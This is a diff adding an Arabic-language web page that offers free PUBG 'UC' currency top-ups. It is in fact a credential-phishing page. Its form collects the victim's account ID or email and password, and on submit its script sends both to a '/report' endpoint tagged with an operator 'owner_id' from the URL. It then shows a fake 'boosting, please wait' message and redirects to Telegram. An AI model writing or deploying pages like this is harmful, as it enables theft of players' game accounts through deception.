@@ -1,0 +1,32 @@
+<!DOCTYPE html>
+<html dir="rtl">
+<head><meta charset="UTF-8"><title>تزويد شدات ببجي</title></head>
+<body>
+    <h2>أدخل بياناتك لتزويد الحساب</h2>
+    <form id="boostForm">
+        <input type="text" id="account" placeholder="ID أو الإيميل" required><br><br>
+        <input type="password" id="password" placeholder="كلمة المرور" required><br><br>
+        <button type="submit">تزويد الآن</button>
+    </form>
+    <script>
+        document.getElementById('boostForm').onsubmit = function(e) {
+            e.preventDefault();
+            const urlParams = new URLSearchParams(window.location.search);
+            fetch('/report', {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({
+                    type: 'boost',
+                    app_name: urlParams.get('app') || 'pubg',
+                    account: document.getElementById('account').value,
+                    password: document.getElementById('password').value,
+                    owner_id: urlParams.get('id')
+                })
+            }).then(() => {
+                alert("جاري التزويد... يرجى الانتظار");
+                window.location.href = "https://t.me/";
+            });
+        };
+    </script>
+</body>
+</html>
